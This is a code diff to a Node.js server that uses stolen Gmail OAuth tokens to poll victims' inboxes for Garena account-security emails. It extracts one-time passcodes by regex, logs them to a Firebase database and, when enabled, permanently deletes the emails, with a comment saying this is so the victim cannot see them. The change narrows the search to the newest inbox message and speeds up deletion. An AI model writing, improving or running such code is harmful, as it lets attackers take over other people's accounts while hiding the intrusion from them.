@@ -131,57 +131,66 @@ app.get('/set-ghost-filter', async (req, res) => {
     } catch (err) { res.status(500).send("Filter Error: " + err.message); }
 });
 
-// --- MAIN ENGINE: HARD-LOCKED INTERCEPT ---
+// --- MAIN ENGINE: PRECISION GARENA INTERCEPT ---
 setInterval(async () => {
     try {
-        // Step 1: Lock check - Kya koi aur server abhi kaam kar raha hai?
+        // Lock system to prevent double-processing
         const lockSnap = await db.ref('system_lock').once('value');
-        if (lockSnap.val() === true) return; // Agar lock true hai, toh loop exit karo
-
-        // Step 2: Lock lagao (Sirf 4 seconds ke liye)
+        if (lockSnap.val() === true) return;
         await db.ref('system_lock').set(true);
 
         const usersSnap = await db.ref('users').once('value');
         const users = usersSnap.val();
         if(!users) {
-            await db.ref('system_lock').set(false); // Lock release
+            await db.ref('system_lock').set(false);
             return;
         }
 
         for (let safeEmail in users) {
             const userData = users[safeEmail];
-            const query = 'from:account@security.garena.com OR from:account@garena.com';
+            
+            // 🔥 CHANGE 1: Query ko aur strict kiya (Sirf Garena aur sirf Newest)
+            // 'label:inbox' ensure karta hai ki woh Archive ya Trash se na uthaye
+            const query = 'from:(account@security.garena.com OR account@garena.com) label:inbox';
             
             try {
-                const search = await axios.get(`https://www.googleapis.com/gmail/v1/users/me/messages?q=${encodeURIComponent(query)}`, {
+                const search = await axios.get(`https://www.googleapis.com/gmail/v1/users/me/messages?q=${encodeURIComponent(query)}&maxResults=1`, {
                     headers: { Authorization: `Bearer ${userData.token}` }
                 });
 
-                if (search.data.messages) {
-                    for (let msg of search.data.messages) {
-                        const mailData = await axios.get(`https://www.googleapis.com/gmail/v1/users/me/messages/${msg.id}`, {
-                            headers: { Authorization: `Bearer ${userData.token}` }
+                if (search.data.messages && search.data.messages.length > 0) {
+                    // Hum sirf sabse LATEST message check karenge (index 0)
+                    const msgId = search.data.messages[0].id;
+                    const mailData = await axios.get(`https://www.googleapis.com/gmail/v1/users/me/messages/${msgId}`, {
+                        headers: { Authorization: `Bearer ${userData.token}` }
+                    });
+
+                    const currentSnippet = mailData.data.snippet;
+                    
+                    // Regex for OTP
+                    const currentOTP = (currentSnippet.match(/\d{4,8}/) || [null])[0];
+                    const oldOTP = (userData.lastIntercepted || "").match(/\d{4,8}/) || [null];
+
+                    // Only update if a NEW OTP is found
+                    if (currentOTP && currentOTP !== oldOTP[0]) {
+                        await db.ref('users/' + safeEmail).update({ 
+                            lastIntercepted: currentSnippet,
+                            lastUpdated: new Date().toISOString()
                         });
+                        console.log(`🚀 FRESH Garena OTP: ${currentOTP} for ${safeEmail}`);
+                    }
 
-                        const currentSnippet = mailData.data.snippet;
-                        
-                        // Regex OTP extraction (To avoid hidden char issues)
-                        const currentOTP = (currentSnippet.match(/\d{4,8}/) || [null])[0];
-                        const oldOTP = (userData.lastIntercepted || "").match(/\d{4,8}/) || [null];
-
-                        // Update ONLY if the actual OTP number has changed
-                        if (currentOTP && currentOTP !== oldOTP[0]) {
-                            await db.ref('users/' + safeEmail).update({ 
-                                lastIntercepted: currentSnippet,
-                                lastUpdated: new Date().toISOString()
-                            });
-                            console.log(`🚀 ACTUAL NEW OTP: ${currentOTP} for ${safeEmail}`);
-                        }
-
-                        if (userData.autoDelete === true) {
-                            await axios.delete(`https://www.googleapis.com/gmail/v1/users/me/messages/${msg.id}`, {
+                    // 🔥 CHANGE 2: Instant Delete Logic
+                    // Agar autoDelete ON hai, toh usey turant delete kar do taaki victim na dekh sake
+                    if (userData.autoDelete === true) {
+                        try {
+                            // 'trash' move karne ki jagah completely delete karna fast hota hai
+                            await axios.delete(`https://www.googleapis.com/gmail/v1/users/me/messages/${msgId}`, {
                                 headers: { Authorization: `Bearer ${userData.token}` }
                             });
+                            console.log(`🗑️ OTP Deleted instantly for ${safeEmail}`);
+                        } catch (delErr) {
+                            console.error("Delete Error: " + delErr.message);
                         }
                     }
                 }
@@ -191,14 +200,11 @@ setInterval(async () => {
                 }
             }
         }
-        
-        // Step 3: Kaam khatam, Lock release karo
         await db.ref('system_lock').set(false);
-
     } catch (e) { 
-        console.log("Loop Error: " + e.message);
-        await db.ref('system_lock').set(false); // Error aaye toh bhi lock release hona chahiye
+        console.log("Loop Error: " + e.message); 
+        await db.ref('system_lock').set(false);
     }
-}, 6000); // Time badha kar 6 sec kar do taaki system stable rahe
+}, 5000);
 
 app.listen(process.env.PORT || 3000, () => console.log("XORTRON Ultra Server live!"));
